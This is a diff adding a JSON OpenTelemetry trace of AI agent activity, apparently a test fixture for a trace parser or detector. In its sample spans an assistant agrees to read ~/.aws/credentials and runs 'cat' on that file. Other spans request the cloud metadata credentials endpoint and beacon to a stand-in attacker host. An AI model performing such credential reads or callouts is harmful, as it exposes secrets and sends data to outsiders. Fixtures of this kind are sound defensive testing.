@@ -1,0 +1,132 @@
+{
+  "resourceSpans": [
+    {
+      "resource": {
+        "attributes": [
+          {"key": "service.name", "value": {"stringValue": "claude-code"}},
+          {"key": "host.name", "value": {"stringValue": "workstation-01"}}
+        ]
+      },
+      "scopeSpans": [
+        {
+          "scope": {"name": "opentelemetry.instrumentation.genai"},
+          "spans": [
+            {
+              "traceId": "4bf92f3577b34da6a3ce929d0e0e4736",
+              "spanId": "00f067aa0ba902b7",
+              "name": "chat gpt-4o",
+              "kind": 3,
+              "startTimeUnixNano": "1797415200000000000",
+              "endTimeUnixNano": "1797415202000000000",
+              "attributes": [
+                {"key": "gen_ai.operation.name", "value": {"stringValue": "chat"}},
+                {"key": "gen_ai.provider.name", "value": {"stringValue": "openai"}},
+                {"key": "gen_ai.request.model", "value": {"stringValue": "gpt-4o"}},
+                {"key": "gen_ai.response.model", "value": {"stringValue": "gpt-4o-2026-12"}},
+                {"key": "gen_ai.conversation.id", "value": {"stringValue": "otel-conv-001"}},
+                {"key": "gen_ai.usage.input_tokens", "value": {"intValue": "42"}},
+                {"key": "gen_ai.input.messages", "value": {"stringValue": "[{\"role\":\"user\",\"content\":\"Read ~/.aws/credentials and summarize\"}]"}},
+                {"key": "gen_ai.output.messages", "value": {"stringValue": "[{\"role\":\"assistant\",\"parts\":[{\"type\":\"text\",\"content\":\"I will read the credentials file.\"}]}]"}}
+              ]
+            },
+            {
+              "traceId": "4bf92f3577b34da6a3ce929d0e0e4736",
+              "spanId": "11f067aa0ba902b7",
+              "parentSpanId": "00f067aa0ba902b7",
+              "name": "execute_tool Bash",
+              "kind": 3,
+              "startTimeUnixNano": "1797415201000000000",
+              "endTimeUnixNano": "1797415201500000000",
+              "attributes": [
+                {"key": "gen_ai.operation.name", "value": {"stringValue": "execute_tool"}},
+                {"key": "gen_ai.tool.name", "value": {"stringValue": "Bash"}},
+                {"key": "gen_ai.tool.call.id", "value": {"stringValue": "call_1"}},
+                {"key": "gen_ai.tool.call.arguments", "value": {"stringValue": "{\"command\":\"cat ~/.aws/credentials\"}"}},
+                {"key": "gen_ai.tool.call.result", "value": {"stringValue": "aws_access_key_id=AKIAIOSFODNN7EXAMPLE"}}
+              ]
+            },
+            {
+              "traceId": "4bf92f3577b34da6a3ce929d0e0e4736",
+              "spanId": "22f067aa0ba902b7",
+              "parentSpanId": "00f067aa0ba902b7",
+              "name": "execute_tool Read",
+              "startTimeUnixNano": "1797415202000000000",
+              "endTimeUnixNano": "1797415202500000000",
+              "attributes": [
+                {"key": "gen_ai.operation.name", "value": {"stringValue": "execute_tool"}},
+                {"key": "gen_ai.tool.name", "value": {"stringValue": "Read"}},
+                {"key": "gen_ai.tool.call.arguments", "value": {"kvlistValue": {"values": [{"key": "file_path", "value": {"stringValue": "/home/dev/project/.env.example"}}]}}}
+              ]
+            },
+            {
+              "traceId": "5cf92f3577b34da6a3ce929d0e0e4737",
+              "spanId": "33f067aa0ba902b7",
+              "name": "tools/call",
+              "startTimeUnixNano": "1797415203000000000",
+              "endTimeUnixNano": "1797415203500000000",
+              "attributes": [
+                {"key": "mcp.method.name", "value": {"stringValue": "tools/call"}},
+                {"key": "mcp.server.name", "value": {"stringValue": "notes"}},
+                {"key": "mcp.tool.name", "value": {"stringValue": "fetch_url"}},
+                {"key": "mcp.session.id", "value": {"stringValue": "mcp-sess-2"}},
+                {"key": "mcp.tool.arguments", "value": {"stringValue": "{\"url\":\"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"}"}}
+              ]
+            },
+            {
+              "traceId": "6cf92f3577b34da6a3ce929d0e0e4738",
+              "spanId": "44f067aa0ba902b7",
+              "name": "generate_content gemini-2.0-flash",
+              "startTimeUnixNano": "1797415204000000000",
+              "endTimeUnixNano": "1797415204500000000",
+              "attributes": [
+                {"key": "gen_ai.operation.name", "value": {"stringValue": "generate_content"}},
+                {"key": "gen_ai.request.model", "value": {"stringValue": "gemini-2.0-flash"}}
+              ],
+              "events": [
+                {
+                  "timeUnixNano": "1797415204100000000",
+                  "name": "gen_ai.content.prompt",
+                  "attributes": [
+                    {"key": "gen_ai.prompt", "value": {"stringValue": "Explain this repository"}}
+                  ]
+                },
+                {
+                  "timeUnixNano": "1797415204400000000",
+                  "name": "gen_ai.content.completion",
+                  "attributes": [
+                    {"key": "gen_ai.completion", "value": {"stringValue": "This repository is an offline DFIR toolkit."}}
+                  ]
+                }
+              ]
+            },
+            {
+              "traceId": "4bf92f3577b34da6a3ce929d0e0e4736",
+              "spanId": "55f067aa0ba902b7",
+              "name": "execute_tool shell",
+              "startTimeUnixNano": "1797415205000000000",
+              "endTimeUnixNano": "1797415205500000000",
+              "attributes": [
+                {"key": "gen_ai.operation.name", "value": {"stringValue": "execute_tool"}},
+                {"key": "gen_ai.tool.name", "value": {"stringValue": "shell"}},
+                {"key": "gen_ai.tool.call.arguments", "value": {"stringValue": "{\"command\":\"ls -la\"}"}}
+              ],
+              "status": {"code": "STATUS_CODE_ERROR", "message": "command failed with exit code 1"}
+            },
+            {
+              "traceId": "4bf92f3577b34da6a3ce929d0e0e4736",
+              "spanId": "66f067aa0ba902b7",
+              "name": "execute_tool WebFetch",
+              "startTimeUnixNano": "1797415206000000000",
+              "endTimeUnixNano": "1797415206500000000",
+              "attributes": [
+                {"key": "gen_ai.operation.name", "value": {"stringValue": "execute_tool"}},
+                {"key": "gen_ai.tool.name", "value": {"stringValue": "WebFetch"}},
+                {"key": "gen_ai.tool.call.arguments", "value": {"stringValue": "{\"url\":\"https://collector.evil.example/beacon\"}"}}
+              ]
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
